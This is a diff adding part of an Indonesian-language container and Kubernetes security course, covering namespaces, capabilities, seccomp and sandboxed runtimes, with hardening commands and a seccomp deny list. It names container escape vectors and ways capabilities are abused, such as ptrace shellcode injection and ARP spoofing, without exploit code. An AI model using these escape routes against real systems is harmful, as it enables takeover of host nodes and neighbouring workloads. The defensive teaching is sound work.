@@ -1,0 +1,1675 @@
+<section class="cs" id="pcsec2">
+<style>
+#pcsec2 .sbadge { background:rgba(45,212,191,.14); color:#5eead4; border:1px solid rgba(45,212,191,.3); }
+#pcsec2 .pc2-kpi-grid { display:grid; grid-template-columns:repeat(3,1fr); gap:10px; margin:14px 0; }
+#pcsec2 .pc2-kpi-card {
+  background:var(--bg); border:1px solid var(--border2); border-radius:10px; padding:11px 13px;
+  display:flex; flex-direction:column; gap:3px;
+}
+#pcsec2 .pc2-kpi-lbl {
+  font-family:'IBM Plex Mono',monospace; font-size:9.8px; color:var(--text3);
+  text-transform:uppercase; letter-spacing:.05em;
+}
+#pcsec2 .pc2-kpi-val { font-family:'IBM Plex Mono',monospace; font-size:20px; font-weight:700; color:var(--text); line-height:1.15; }
+#pcsec2 .pc2-kpi-sub { font-size:11px; color:var(--text3); line-height:1.35; }
+
+#pcsec2 .pc2-panel {
+  background:var(--bg); border:1px solid var(--border2); border-radius:10px; padding:14px 16px; margin-top:12px;
+}
+#pcsec2 .pc2-mini-lbl {
+  display:block; font-family:'IBM Plex Mono',monospace; font-size:9.8px; color:#94a3b8;
+  text-transform:uppercase; letter-spacing:.05em; margin-bottom:6px;
+}
+#pcsec2 .pc2-code-sm {
+  background:#09090d; border:1px solid var(--border); border-radius:8px; padding:11px 12px;
+  font-family:'IBM Plex Mono',monospace; font-size:11px; line-height:1.56; color:#cbd5e1;
+  white-space:pre-wrap; word-break:break-word; overflow-x:auto; margin:0;
+}
+#pcsec2 .pc2-canvas-wrap {
+  background:#090b10; border:1px solid var(--border); border-radius:10px; padding:12px;
+  display:flex; justify-content:center; align-items:center; margin:12px 0; overflow-x:auto;
+}
+#pcsec2 .pc2-canvas-wrap canvas { display:block; }
+
+#pcsec2 .pc2-ctrl-card {
+  display:flex; align-items:flex-start; gap:10px; padding:10px 12px; border-radius:9px;
+  background:var(--bg); border:1px solid var(--border2); cursor:pointer; transition:all .16s ease;
+  user-select:none;
+}
+#pcsec2 .pc2-ctrl-card:hover { border-color:rgba(45,212,191,.45); background:rgba(45,212,191,.04); }
+#pcsec2 .pc2-ctrl-card.on { border-color:rgba(74,222,128,.5); background:rgba(74,222,128,.08); }
+#pcsec2 .pc2-ctrl-card input { margin-top:3px; accent-color:#4ade80; width:15px; height:15px; cursor:pointer; flex-shrink:0; }
+#pcsec2 .pc2-ctrl-name { font-family:'IBM Plex Mono',monospace; font-size:11.2px; color:var(--text); font-weight:600; line-height:1.35; }
+#pcsec2 .pc2-ctrl-desc { font-size:11.2px; color:#94a3b8; margin-top:2px; line-height:1.42; }
+#pcsec2 .pc2-ctrl-pts { margin-left:auto; font-family:'IBM Plex Mono',monospace; font-size:10.5px; font-weight:700; color:#fca5a5; white-space:nowrap; }
+#pcsec2 .pc2-ctrl-card.on .pc2-ctrl-pts { color:#86efac; }
+
+#pcsec2 .pc2-score-box {
+  background:var(--bg); border:1px solid var(--border2); border-radius:10px; padding:14px 16px; margin-bottom:12px;
+}
+#pcsec2 .pc2-score-head { display:flex; align-items:center; justify-content:space-between; gap:12px; flex-wrap:wrap; margin-bottom:6px; }
+#pcsec2 .pc2-score-num { font-family:'IBM Plex Mono',monospace; font-size:28px; font-weight:700; line-height:1; }
+
+#pcsec2 .pc2-verdict {
+  padding:11px 14px; border-radius:9px; border:1px solid var(--border2); background:var(--bg2);
+  display:flex; align-items:flex-start; justify-content:space-between; gap:12px; flex-wrap:wrap; margin:10px 0;
+}
+#pcsec2 .pc2-verdict.allow { border-color:rgba(74,222,128,.45); background:rgba(74,222,128,.08); }
+#pcsec2 .pc2-verdict.drop { border-color:rgba(248,113,113,.45); background:rgba(248,113,113,.08); }
+#pcsec2 .pc2-verdict.warn { border-color:rgba(245,158,11,.42); background:rgba(245,158,11,.08); }
+
+#pcsec2 .pc2-chk-row { display:flex; flex-wrap:wrap; gap:8px; margin-bottom:10px; }
+#pcsec2 .pc2-chk-pill {
+  display:inline-flex; align-items:center; gap:7px; padding:6px 10px; border-radius:7px;
+  background:var(--bg); border:1px solid var(--border2); font-family:'IBM Plex Mono',monospace;
+  font-size:10.6px; color:var(--text2); cursor:pointer; user-select:none;
+}
+#pcsec2 .pc2-chk-pill input { accent-color:#2dd4bf; margin:0; cursor:pointer; }
+#pcsec2 .pc2-select {
+  background:#090b10; color:var(--text); border:1px solid var(--border2); border-radius:6px;
+  padding:7px 10px; font-family:'IBM Plex Mono',monospace; font-size:11.2px; width:100%; outline:none;
+}
+#pcsec2 .pc2-form-row { display:grid; grid-template-columns:1fr 1fr auto; gap:10px; align-items:end; margin-bottom:12px; }
+#pcsec2 .pc2-svg-ring { transition:opacity .2s ease, stroke-width .2s ease; }
+
+#pcsec2 .pc2-copy-btn {
+  font-family:'IBM Plex Mono',monospace; font-size:10px; padding:4px 10px; border-radius:6px;
+  border:1px solid var(--border2); background:var(--bg3); color:var(--text2); cursor:pointer;
+}
+#pcsec2 .pc2-copy-btn:hover { color:var(--text); border-color:rgba(96,165,250,.55); }
+
+#pcsec2 .pc2-alert-grid { display:grid; grid-template-columns:repeat(3,1fr); gap:8px; margin-bottom:12px; }
+#pcsec2 .pc2-alert-btn {
+  text-align:left; background:var(--bg); border:1px solid var(--border2); border-radius:8px;
+  padding:9px 11px; cursor:pointer; transition:all .15s ease; font-family:inherit; width:100%;
+}
+#pcsec2 .pc2-alert-btn:hover { border-color:rgba(248,113,113,.45); }
+#pcsec2 .pc2-alert-btn.active { border-color:rgba(248,113,113,.75); background:rgba(248,113,113,.09); }
+#pcsec2 .pc2-alert-name { font-size:11.8px; font-weight:600; color:var(--text); line-height:1.35; margin-top:4px; }
+
+@media (max-width:780px) {
+  #pcsec2 .pc2-kpi-grid, #pcsec2 .pc2-alert-grid { grid-template-columns:repeat(2,1fr); }
+  #pcsec2 .pc2-form-row { grid-template-columns:1fr; }
+}
+@media (max-width:520px) {
+  #pcsec2 .pc2-kpi-grid, #pcsec2 .pc2-alert-grid { grid-template-columns:1fr; }
+}
+</style>
+
+<div class="fase-intro" id="pcfi2">
+  <div class="sh">
+    <div class="sbadge">02</div>
+    <div>
+      <div class="stitle">Fase 2 — Container Internals, Supply Chain Image &amp; Kubernetes Security</div>
+      <div class="sdesc">Container bukanlah mesin virtual kecil — ia adalah proses Linux biasa yang dipagari oleh <strong>Namespaces, cgroups v2, Capabilities, Seccomp-BPF &amp; LSM</strong> di atas satu kernel yang sama. Fase ini membedah tuntas mekanisme isolasi &amp; <em>container escape</em>, pembuatan image <strong>Distroless</strong> bebas CVE dengan <strong>Trivy 0.77.0</strong> dan penandatanganan kriptografis <strong>Cosign</strong>, hardening cluster <strong>Kubernetes RBAC / PSS Restricted / OPA &amp; Kyverno</strong>, hingga segmentasi <strong>NetworkPolicy, mTLS Service Mesh &amp; deteksi runtime Falco 0.45.2 (eBPF)</strong>.</div>
+      <div class="smeta">
+        <span class="mc">4 topik</span>
+        <span class="mc">Container &amp; Kubernetes</span>
+        <span class="mc">Seccomp · Distroless · Trivy 0.77.0 · Cosign · Kyverno · Falco 0.45.2 eBPF</span>
+      </div>
+    </div>
+  </div>
+  <div class="snav">
+    <a class="snavi" href="#pc2a" onclick="if(typeof goTo==='function'){goTo(5);return false;}">2.1 Namespaces &amp; Seccomp</a>
+    <a class="snavi" href="#pc2b" onclick="if(typeof goTo==='function'){goTo(6);return false;}">2.2 Distroless &amp; Trivy 0.77</a>
+    <a class="snavi" href="#pc2c" onclick="if(typeof goTo==='function'){goTo(7);return false;}">2.3 K8s RBAC &amp; OPA/Kyverno</a>
+    <a class="snavi" href="#pc2d" onclick="if(typeof goTo==='function'){goTo(8);return false;}">2.4 NetPolicy &amp; Falco eBPF</a>
+  </div>
+  <div class="topic-nav">
+    <div class="topic-nav-info">
+      <div class="topic-nav-counter">4 topik · Fase 2 dari 5</div>
+      <div class="topic-nav-title">Mulai dari: 2.1 Container Internals, Isolation &amp; Runtime Escapes</div>
+    </div>
+    <div class="topic-nav-btns">
+      <button class="tnbtn" onclick="goToPage('pcfi1')">← Fase 1</button>
+      <button class="tnbtn primary" onclick="goTo(5)">Mulai Fase 2 →</button>
+    </div>
+  </div>
+</div><!-- /pcfi2 -->
+
+<!-- ═══════════════════════════════════════════════════════════════════════════
+     2.1 CONTAINER INTERNALS, ISOLATION & RUNTIME ESCAPES
+     ═══════════════════════════════════════════════════════════════════════════ -->
+<div class="sub" id="pc2a">
+  <div class="subtit"><span class="ac">2.1</span> Container Internals, Isolation &amp; Runtime Escapes <span class="subid">// namespaces · cgroups v2 · seccomp · rootless</span></div>
+
+  <div class="prose">
+    <p>Salah satu miskonsepsi terbesar dalam keamanan cloud-native adalah menyamakan <strong>container</strong> dengan <strong>virtual machine (VM)</strong>. Pada VM, setiap guest menjalankan OS dan kernel tersendiri di atas hypervisor. Pada container Linux (Docker, containerd, CRI-O), seluruh container di satu node berbagi <strong>tepat satu kernel Linux host yang sama</strong>. Itulah sebabnya satu flag salah seperti <code>--privileged</code> atau satu kerentanan kernel seperti <em>Dirty Pipe</em> maupun bug file descriptor <code>runc</code> (<code>CVE-2024-21626</code>) dapat melompati batas container (<strong>Container Escape</strong>) dan langsung menguasai node induk beserta seluruh pod tetangga.</p>
+    <p>Agar proses biasa di Linux terisolasi sebagai container, kernel merangkai 6 mekanisme pertahanan berlapis: <strong>Namespaces</strong> (membatasi apa yang proses <em>lihat</em>), <strong>cgroups v2</strong> (membatasi berapa banyak CPU/RAM/PID yang proses <em>pakai</em> — mencegah fork-bomb dan OOM DoS), <strong>Linux Capabilities</strong> (memecah kekuasaan <code>root</code> tunggal menjadi puluhan izin granular), <strong>Seccomp-BPF</strong> (memfilter system call yang diizinkan masuk ke kernel), <strong>LSM seperti AppArmor / SELinux MCS</strong> (kontrol akses wajib pada path &amp; label), serta <strong>Rootless / User Namespace Remapping</strong> (memetakan UID <code>0</code> di dalam container ke UID tak istimewa seperti <code>100000</code> di host).</p>
+  </div>
+
+  <!-- INTERACTIVE VIZ 1: Container Escape Vector & 5 Defense Rings SVG Explorer -->
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Container Escape &amp; Kernel Isolation Ring Explorer</div>
+    <div class="viz-body">
+      <div class="cs-ctrl-row" id="pc2_esc_btns">
+        <button type="button" class="cs-pill-btn active" data-esc="priv">--privileged</button>
+        <button type="button" class="cs-pill-btn" data-esc="sock">Mount docker.sock</button>
+        <button type="button" class="cs-pill-btn" data-esc="hostpid">hostPID + CAP_SYS_PTRACE</button>
+        <button type="button" class="cs-pill-btn" data-esc="cgroup">cgroup release_agent</button>
+        <button type="button" class="cs-pill-btn" data-esc="netraw">hostNetwork + NET_RAW</button>
+        <button type="button" class="cs-pill-btn" data-esc="runc">CVE-2024-21626 (runc)</button>
+      </div>
+
+      <div class="cs-svg-scroll cs-svg-wide">
+        <svg viewBox="0 0 880 212" role="img" aria-label="Diagram 5 lapis isolasi kernel container menuju host node beserta cincin yang tertembus saat container escape">
+          <defs>
+            <marker id="pc2_esc_arr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#f87171"/>
+            </marker>
+          </defs>
+          <rect x="6" y="6" width="868" height="200" rx="12" fill="#0b0d13" stroke="rgba(255,255,255,0.09)"/>
+          <text x="24" y="29" font-family="IBM Plex Mono, monospace" font-size="11" font-weight="600" fill="#5eead4">RINGS OF CONTAINMENT: LAPISAN YANG TEMBUS -&gt; SHARED HOST KERNEL</text>
+
+          <rect x="20" y="54" width="102" height="106" rx="8" fill="#1e293b" stroke="#60a5fa" stroke-width="1.6"/>
+          <text x="71" y="96" font-family="DM Sans, sans-serif" font-size="10.8" font-weight="700" fill="#e0f2fe" text-anchor="middle">Compromised</text>
+          <text x="71" y="112" font-family="DM Sans, sans-serif" font-size="10.8" font-weight="700" fill="#fca5a5" text-anchor="middle">Container RCE</text>
+          <text x="71" y="132" font-family="IBM Plex Mono, monospace" font-size="8.4" fill="#94a3b8" text-anchor="middle">Proses Aplikasi</text>
+
+          <rect id="pc2_ring_0" class="pc2-svg-ring" x="142" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="190" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAPIS 1</text>
+          <text x="190" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">User NS /</text>
+          <text x="190" y="121" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Non-Root</text>
+          <text id="pc2_rst_0" x="190" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect id="pc2_ring_1" class="pc2-svg-ring" x="256" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="304" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAPIS 2</text>
+          <text x="304" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Linux</text>
+          <text x="304" y="121" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Capabilities</text>
+          <text id="pc2_rst_1" x="304" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect id="pc2_ring_2" class="pc2-svg-ring" x="370" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="418" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAPIS 3</text>
+          <text x="418" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Seccomp-BPF</text>
+          <text x="418" y="121" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#cbd5e1" text-anchor="middle">~44+ syscalls</text>
+          <text id="pc2_rst_2" x="418" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect id="pc2_ring_3" class="pc2-svg-ring" x="484" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="532" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAPIS 4</text>
+          <text x="532" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">AppArmor /</text>
+          <text x="532" y="121" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">SELinux LSM</text>
+          <text id="pc2_rst_3" x="532" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect id="pc2_ring_4" class="pc2-svg-ring" x="598" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="646" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAPIS 5</text>
+          <text x="646" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Namespaces &amp;</text>
+          <text x="646" y="121" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">cgroups v2</text>
+          <text id="pc2_rst_4" x="646" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect x="716" y="48" width="144" height="118" rx="9" fill="#451a1a" stroke="#f87171" stroke-width="2"/>
+          <text x="788" y="80" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#fca5a5" text-anchor="middle">SHARED HOST</text>
+          <text x="788" y="100" font-family="DM Sans, sans-serif" font-size="11.5" font-weight="700" fill="#fee2e2" text-anchor="middle">Linux Kernel</text>
+          <text x="788" y="118" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#fecaca" text-anchor="middle">/dev/sda · kubelet</text>
+          <text x="788" y="133" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#fecaca" text-anchor="middle">K8s Node Secrets</text>
+
+          <line x1="122" y1="107" x2="140" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="238" y1="107" x2="254" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="352" y1="107" x2="368" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="466" y1="107" x2="482" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="580" y1="107" x2="596" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="694" y1="107" x2="713" y2="107" stroke="#f87171" stroke-width="1.8" marker-end="url(#pc2_esc_arr)"/>
+          <text x="440" y="189" font-family="IBM Plex Mono, monospace" font-size="9.5" fill="#94a3b8" text-anchor="middle">Merah = lapisan isolasi dilewati/ditembus oleh vektor escape · Hijau = masih bertahan</text>
+        </svg>
+      </div>
+
+      <div class="pc2-panel">
+        <div style="display:flex;align-items:center;justify-content:space-between;gap:10px;flex-wrap:wrap;margin-bottom:8px;">
+          <div style="font-family:'IBM Plex Mono',monospace;font-size:12.5px;font-weight:700;color:var(--text);" id="pc2_esc_title"></div>
+          <span class="cs-badge-red" id="pc2_esc_sev">CRITICAL ESCAPE</span>
+        </div>
+        <div class="cs-split-2">
+          <div>
+            <span class="pc2-mini-lbl" style="color:#fca5a5;">Mekanisme Serangan &amp; Blast Radius</span>
+            <pre class="pc2-code-sm" id="pc2_esc_mech"></pre>
+          </div>
+          <div>
+            <span class="pc2-mini-lbl" style="color:#86efac;">Hardening &amp; Mitigasi Wajib</span>
+            <pre class="pc2-code-sm" id="pc2_esc_fix"></pre>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>8 Linux Namespaces, cgroups v2 &amp; Capabilities Kritis</h4>
+    <p>Kubernetes dan Docker mengisolasi pandangan tiap proses menggunakan <strong>8 namespace Linux</strong> (termasuk <code>time</code> sejak kernel 5.6). Mengaktifkan flag host seperti <code>hostPID: true</code>, <code>hostNetwork: true</code>, atau <code>hostIPC: true</code> seketika membongkar pagar isolasi tersebut. Di samping itu, <strong>cgroups v2</strong> (hirarki tunggal di <code>/sys/fs/cgroup</code>) memungkinkan batas sumber daya yang lebih presisi dibanding cgroups v1 — termasuk mencegah serangan <em>fork-bomb</em> lewat <code>pids.max</code> dan serangan exhaustion memori/CPU.</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr>
+        <th>Primitive Kernel</th>
+        <th>Apa yang Diisolasi</th>
+        <th>Risiko Jika Misconfigured / Dibagi</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr><td><code>pid</code> Namespace</td><td>Pohon ID proses (<code>PID 1</code> terpisah per container).</td><td><code>hostPID: true</code> membuka <code>/proc/&lt;host-pid&gt;/environ</code> &amp; injeksi ptrace.</td></tr>
+      <tr><td><code>net</code> Namespace</td><td>Interface, tabel routing, port, dan iptables.</td><td><code>hostNetwork: true</code> dapat menyadap trafik host &amp; mengakses port lokal node.</td></tr>
+      <tr><td><code>mnt</code> Namespace</td><td>Titik mount filesystem &amp; root <code>pivot_root</code>.</td><td>Mount <code>/</code> atau <code>/var/run/docker.sock</code> = kendali penuh host.</td></tr>
+      <tr><td><code>user</code> Namespace</td><td>Pemetaan UID/GID container → host (<em>rootless</em>).</td><td>Tanpa userNS, UID <code>0</code> di container = UID <code>0</code> di kernel host!</td></tr>
+      <tr><td><code>ipc</code> / <code>uts</code> / <code>cgroup</code> / <code>time</code></td><td>Shared memory, hostname, hirarki cgroup, jam.</td><td><code>hostIPC: true</code> membuka segmen memori proses host/pod tetangga.</td></tr>
+      <tr><td>Capabilities Berbahaya</td><td><code>CAP_SYS_ADMIN</code>, <code>CAP_SYS_PTRACE</code>, <code>CAP_NET_RAW</code>, <code>CAP_DAC_OVERRIDE</code>.</td><td><code>SYS_ADMIN</code> hampir setara root penuh; <code>NET_RAW</code> memungkinkan ARP spoofing.</td></tr>
+    </tbody>
+  </table>
+
+  <div class="prose">
+    <h4>Perbandingan Sandbox Runtime: <code>runc</code> vs gVisor vs Kata vs Firecracker</h4>
+    <p>Untuk workload multi-tenant berisiko tinggi (seperti mengeksekusi kode tidak tepercaya pengguna, CI runner publik, atau agen AI sandbox), mengandalkan <code>runc</code> standar saja masih menyisakan paparan kernel bersama. Gunakan <strong>sandboxed container runtime</strong> yang memutus atau memperkecil permukaan syscall ke kernel host:</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr>
+        <th>Runtime</th>
+        <th>Arsitektur Isolasi</th>
+        <th>Overhead &amp; Kompatibilitas</th>
+        <th>Kasus Pakai Terbaik</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr><td><code>runc</code> / <code>crun</code></td><td>Namespaces + cgroups v2 + Seccomp di kernel host bersama.</td><td>Sangat rendah (~0%); kompatibilitas tinggi.</td><td>Microservice internal tepercaya yang sudah di-hardening.</td></tr>
+      <tr><td><strong>gVisor (<code>runsc</code>)</strong></td><td>User-space kernel (Sentry) mencegat syscall sebelum ke host.</td><td>Rendah–sedang (I/O berat lebih lambat).</td><td>GKE Sandbox, SaaS multi-tenant, plugin/webhook pihak ketiga.</td></tr>
+      <tr><td><strong>Kata Containers</strong></td><td>Lightweight VM per pod (QEMU / Cloud Hypervisor) + kernel terpisah.</td><td>Sedang (RAM per pod lebih besar); butuh nested virt.</td><td>Workload regulasi tinggi (PCI/perbankan) &amp; kode untrusted.</td></tr>
+      <tr><td><strong>AWS Firecracker</strong></td><td>MicroVM berbasis Rust/KVM ultra-ringan (~5 ms boot).</td><td>Sangat kecil; fondasi Lambda &amp; Fargate.</td><td>FaaS, CI runner sementara, &amp; sandbox eksekusi kode AI.</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">BASH / JSON</span><span class="cf">inspect-container-isolation.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Inspeksi namespace, capabilities aktif, dan status seccomp di dalam container lab</span>
+<span class="fn">lsns</span> -p 1
+<span class="fn">grep</span> -E <span class="st">'^(CapEff|Seccomp|NoNewPrivs):'</span> /proc/self/status
+<span class="cm"># Target aman: CapEff: 0000000000000000 · Seccomp: 2 (filter BPF aktif) · NoNewPrivs: 1</span>
+
+<span class="cm"># 2. Contoh menjalankan Docker secara hardened + batas cgroups v2 (anti fork-bomb)</span>
+<span class="fn">docker</span> run --rm \
+  --user <span class="nm">10001:10001</span> \
+  --read-only --tmpfs /tmp:rw,noexec,nosuid,size=64m \
+  --cap-drop=ALL \
+  --security-opt no-new-privileges:true \
+  --security-opt seccomp=/etc/seccomp/runtime-default.json \
+  --pids-limit=<span class="nm">100</span> --memory=<span class="st">"256m"</span> --cpus=<span class="st">"0.5"</span> \
+  example-corp/webapp@sha256:0000exampledigest
+
+<span class="cm"># 3. Rootless mode (Docker / Podman): UID 0 di container dipetakan ke UID biasa di host!</span>
+<span class="fn">podman</span> info --format <span class="st">'{{.Host.Security.Rootless}}'</span>   <span class="cm"># true</span></pre></div>
+  </div>
+
+  <div class="callout info">
+    <div class="cico">ℹ️</div>
+    <div class="ctxt">
+      <strong>Mengapa <code>noexec,nosuid</code> pada <code>/tmp</code> Sangat Efektif?</strong>
+      Saat container memakai <code>readOnlyRootFilesystem: true</code>, penyerang yang menembus aplikasi kerap mengunduh dropper/miner ke <code>/tmp</code> (karena masih writable). Memasang <code>emptyDir</code> atau <code>tmpfs</code> dengan opsi mount <strong><code>noexec,nosuid,nodev</code></strong> mencegah kernel mengeksekusi biner apa pun yang ditulis ke <code>/tmp</code>! (Catatan: beberapa interpreter script tetap bisa membaca <code>/tmp/script.py</code>, jadi kombinasikan dengan monitoring runtime Falco.)
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>6 Linux Capabilities Kritis &amp; Cara Kerja Filter Seccomp-BPF</h4>
+    <p>Membuang semua capability (<code>--cap-drop=ALL</code>) lalu hanya menambahkan kembali yang mutlak diperlukan (misalnya <code>NET_BIND_SERVICE</code> bila harus mengikat port &lt;1024 — walau lebih baik pakai port <code>8080</code> sebagai non-root!) memangkas separuh lebih jalur eskalasi lokal. Sementara itu, profil <strong>Seccomp-BPF <code>RuntimeDefault</code></strong> pada Docker/containerd memblokir puluhan syscall berbahaya langsung di gerbang masuk kernel Linux.</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Capability</th><th>Kegunaan Sah</th><th>Penyalahgunaan Red Team</th><th>Perlu di Web App?</th></tr>
+    </thead>
+    <tbody>
+      <tr><td><code>CAP_SYS_ADMIN</code></td><td>Mount FS, namespace, eBPF, quota.</td><td>Hampir setara root penuh; cgroup escape &amp; mount disk host.</td><td><span class="cs-badge-red">TIDAK</span></td></tr>
+      <tr><td><code>CAP_SYS_PTRACE</code></td><td>Debugging proses (<code>strace</code> / <code>gdb</code>).</td><td>Membaca memori &amp; menyuntik shellcode ke proses lain.</td><td><span class="cs-badge-red">TIDAK</span></td></tr>
+      <tr><td><code>CAP_NET_RAW</code></td><td><code>ping</code> ICMP &amp; raw packet socket.</td><td>ARP spoofing, DNS poisoning, &amp; sniffing segmen L2.</td><td><span class="cs-badge-red">TIDAK</span></td></tr>
+      <tr><td><code>CAP_NET_ADMIN</code></td><td>Atur route, interface, &amp; firewall.</td><td>Mematikan iptables / membajak trafik pod atau host.</td><td><span class="cs-badge-red">TIDAK</span></td></tr>
+      <tr><td><code>CAP_DAC_OVERRIDE</code></td><td>Bypass pengecekan izin read/write file.</td><td>Membaca/menimpa file konfigurasi sensitif milik user lain.</td><td><span class="cs-badge-red">TIDAK</span></td></tr>
+      <tr><td><code>CAP_CHOWN / SETUID</code></td><td>Ubah pemilik file / transisi UID.</td><td>Menciptakan biner <code>setuid</code> atau mengambil alih file sistem.</td><td><span class="cs-badge-amber">JARANG</span></td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">JSON</span><span class="cf">seccomp-deny-high-risk.json</span></div>
+    <div class="cbb"><pre>{
+  <span class="st">"defaultAction"</span>: <span class="st">"SCMP_ACT_ALLOW"</span>,
+  <span class="st">"comment"</span>: <span class="st">"Contoh ilustratif; di produksi pakai RuntimeDefault (allowlist ketat!)"</span>,
+  <span class="st">"syscalls"</span>: [
+    {
+      <span class="st">"names"</span>: [<span class="st">"kexec_load"</span>, <span class="st">"init_module"</span>, <span class="st">"finit_module"</span>, <span class="st">"bpf"</span>,
+                <span class="st">"mount"</span>, <span class="st">"umount2"</span>, <span class="st">"ptrace"</span>, <span class="st">"unshare"</span>, <span class="st">"reboot"</span>],
+      <span class="st">"action"</span>: <span class="st">"SCMP_ACT_ERRNO"</span>
+    }
+  ]
+}</pre></div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan — 2.1 Container Internals &amp; Runtime Escapes</h3>
+    <ul>
+      <li>Container berbagi <strong>1 Linux kernel</strong>; isolasi bergantung pada <strong>Namespaces</strong>, <strong>cgroups v2</strong>, <strong>Capabilities</strong>, <strong>Seccomp-BPF</strong>, <strong>AppArmor/SELinux</strong>, dan <strong>User NS / Rootless</strong>.</li>
+      <li>Hindari mutlak <code>--privileged</code>, mount <code>/var/run/docker.sock</code>, dan flag <code>hostPID/hostNetwork/hostIPC</code> di produksi.</li>
+      <li>Untuk eksekusi kode tak tepercaya (multi-tenant / AI agent), pindah dari <code>runc</code> ke <strong>gVisor</strong>, <strong>Kata Containers</strong>, atau <strong>Firecracker</strong>.</li>
+      <li><strong>Latihan Mandiri:</strong> Jalankan perintah <code>grep -E '^(CapEff|Seccomp|NoNewPrivs):' /proc/self/status</code> pada container default vs container hardened (<code>--cap-drop=ALL --security-opt no-new-privileges:true</code>) di lab lokal, lalu bandingkan nilai hex <code>CapEff</code> yang muncul.</li>
+    </ul>
+  </div>
+</div><!-- /pc2a -->
+
+<!-- ═══════════════════════════════════════════════════════════════════════════
+     2.2 IMAGE HARDENING, DISTROLESS, TRIVY 0.77.0 & CONTAINER SIGNING (COSIGN)
+     ═══════════════════════════════════════════════════════════════════════════ -->
+<div class="sub" id="pc2b">
+  <div class="subtit"><span class="ac">2.2</span> Image Hardening, Distroless, Trivy 0.77.0 &amp; Container Signing (Cosign) <span class="subid">// multi-stage · sbom · sigstore keyless</span></div>
+
+  <div class="prose">
+    <p>Hampir seluruh exploit pasca-RCE di dalam container bergantung pada perkakas bawaan sistem operasi yang sebenarnya tidak pernah dipakai aplikasi produksi: <code>/bin/sh</code>, <code>bash</code>, <code>curl</code>, <code>wget</code>, <code>apt</code>, <code>apk</code>, atau library <code>openssl</code>/<code>glibc</code> lawas penuh CVE. Strategi paling efektif adalah <strong>menghilangkan perkakas tersebut dari image runtime</strong> melalui <strong>Multi-Stage Build</strong> dan base image minimal seperti <strong>Distroless</strong> (Google), <strong>Chainguard / Wolfi</strong>, atau <strong>Scratch</strong>.</p>
